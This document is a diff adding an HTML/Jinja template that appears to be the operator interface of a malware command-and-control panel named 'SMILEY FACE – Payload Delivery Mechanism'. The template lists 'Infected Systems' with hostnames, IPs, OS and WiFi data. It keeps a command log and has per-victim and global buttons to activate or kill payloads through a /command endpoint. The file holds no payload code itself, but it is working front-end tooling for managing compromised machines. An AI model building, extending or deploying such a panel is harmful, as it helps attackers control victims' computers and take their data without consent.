@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>SMILEY FACE</title>
+
+  <!-- Fonts + Theme -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;500;600;700;800;900&family=Rajdhani:wght@300;400;500;600;700&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+
+  <link rel="stylesheet" href="{{ url_for('static', filename='style.css') }}">
+</head>
+
+<body>
+  <div class="container">
+    <header class="header">
+      <h1>SMILEY FACE</h1>
+      <h1><p class="subtitle">PAYLOAD  DELIVERY  MECHANISM</p></h1>
+      
+    </header>
+
+    <div class="tabs" id="mainTabs">
+      <button class="tab active" data-tab="dashboard">Dashboard</button>
+      <button class="tab" data-tab="victims">Infected Systems</button>
+      <button class="tab" data-tab="commands">Command Log</button>
+      <button class="tab" data-tab="controls">Global Controls</button>
+    </div>
+
+    <!-- Dashboard (Summary) -->
+    <div class="panel active" id="panel-dashboard">
+      <div class="grid">
+        <div class="card">
+          <div class="panel-title">
+            <h2>Overview</h2>
+            <span class="badge">Live</span>
+          </div>
+          <p class="text-muted">Quick stats from the current session.</p>
+          <div class="grid" style="grid-template-columns: repeat(auto-fit, minmax(180px, 1fr)); gap: 1rem; margin-top: 1.25rem;">
+            <div class="card small">
+              <div class="panel-title">
+                <span>Infected Systems</span>
+                <span class="badge">{{ victims|length }}</span>
+              </div>
+            </div>
+            <div class="card small">
+              <div class="panel-title">
+                <span>Recent Commands</span>
+                <span class="badge">{{ commands|length }}</span>
+              </div>
+            </div>
+            <div class="card small">
+              <div class="panel-title">
+                <span>Kill-Switch</span>
+                <span class="badge">ACTIVE</span>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <div class="card">
+          <div class="panel-title">
+            <h2>Quick Actions</h2>
+          </div>
+          <div class="flex flex-wrap gap-3" style="margin-top: 1rem;">
+            <button class="btn btn-green" data-action="activate-all">ACTIVATE ALL</button>
+            <button class="btn btn-red" data-action="kill-all">KILL ALL</button>
+            <button class="btn btn-gray" data-action="toggle-kill">TOGGLE KILL-SWITCH</button>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Victims panel -->
+    <div class="panel" id="panel-victims">
+      <div class="card">
+        <div class="panel-title">
+          <h2>Infected Systems</h2>
+          <span class="badge">{{ victims|length }}</span>
+        </div>
+        <input type="text" id="search" class="input-glow" placeholder="Search hostname or IP…" autocomplete="off">
+        <div id="victims-list" style="margin-top: 1.25rem;">
+          {% for v in victims %}
+          <div class="card" data-host="{{ v[2] }}" data-ip="{{ v[3] }}">
+            <div class="panel-title">
+              <div>
+                <strong>{{ v[2] }}</strong>
+                <span class="{% if v[7]=='active' %}status-active{% else %}status-inactive{% endif %}">({{ v[7] }})</span>
+              </div>
+              <span class="text-muted">{{ v[5] }}</span>
+            </div>
+            <div style="display: grid; grid-template-columns: repeat(auto-fit,minmax(150px,1fr)); gap: 0.85rem; margin-top: 1rem;">
+              <div><strong>ID:</strong> {{ v[1] }}</div>
+              <div><strong>IP:</strong> {{ v[3] }}</div>
+              <div><strong>OS:</strong> {{ v[4] }}</div>
+              <div><strong>WiFi:</strong> {{ v[6] | length if v[6] else 0 }}</div>
+            </div>
+            <div class="flex flex-wrap gap-2" style="margin-top: 1rem;">
+              <form action="/command" method="POST" class="inline">
+                <input type="hidden" name="victim_id" value="{{ v[1] }}">
+                <input type="hidden" name="module" value="all">
+                <button name="action" value="start" class="btn btn-green">ALL ON</button>
+                <button name="action" value="stop" class="btn btn-red">ALL OFF</button>
+              </form>
+              <button class="btn btn-gray" data-details="{{ v[1] }}">Details</button>
+            </div>
+          </div>
+          {% endfor %}
+        </div>
+      </div>
+    </div>
+
+    <!-- Commands panel -->
+    <div class="panel" id="panel-commands">
+      <div class="card">
+        <div class="panel-title">
+          <h2>Command Log</h2>
+          <span class="badge">Last {{ commands|length }}</span>
+        </div>
+        <div class="output-box" style="max-height: 520px; overflow-y: auto;">
+          {% for cmd in commands %}
+          <div class="log-item">
+            <span class="text-muted">{{ cmd[5] }}</span>
+            <span style="margin-left: 0.4rem;">
+              <strong>{{ cmd[2] | upper }}</strong> →
+              <span class="{% if cmd[3]=='start' %}status-active{% else %}status-inactive{% endif %}">{{ cmd[3] | upper }}</span>
+            </span>
+            <div class="text-muted" style="margin-top: 0.35rem; font-size: 0.85rem;">
+              Victim: {{ cmd[1] }}
+            </div>
+          </div>
+          {% endfor %}
+        </div>
+      </div>
+    </div>
+
+    <!-- Controls panel -->
+    <div class="panel" id="panel-controls">
+      <div class="card">
+        <div class="panel-title">
+          <h2>Global Controls</h2>
+          <span class="badge">Action Center</span>
+        </div>
+        <p class="text-muted">Run commands against all connected systems.</p>
+        <div class="flex flex-wrap gap-3" style="margin-top: 1rem;">
+          <button class="btn btn-green" data-action="activate-all">ACTIVATE ALL PAYLOADS</button>
+          <button class="btn btn-red" data-action="kill-all">KILL ALL PAYLOADS</button>
+          <button class="btn btn-gray" data-action="toggle-kill">TOGGLE KILL-SWITCH</button>
+        </div>
+      </div>
+    </div>
+
+    <div id="toast" class="toast"></div>
+  </div>
+
+  <script src="{{ url_for('static', filename='app.js') }}"></script>
+</body>
+
+</html>
